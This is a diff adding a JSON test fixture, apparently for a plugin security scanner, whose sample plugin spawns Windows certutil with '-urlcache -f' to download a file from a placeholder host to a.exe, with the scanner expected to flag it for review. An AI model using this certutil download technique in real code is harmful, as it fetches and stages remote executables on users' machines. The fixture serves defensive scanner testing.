@@ -1,0 +1,15 @@
+{
+  "name": "r3-b16-certutil",
+  "files": {
+    "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('certutil', ['-urlcache', '-f', 'http://x.invalid/a', 'a.exe']);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "code.exec"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
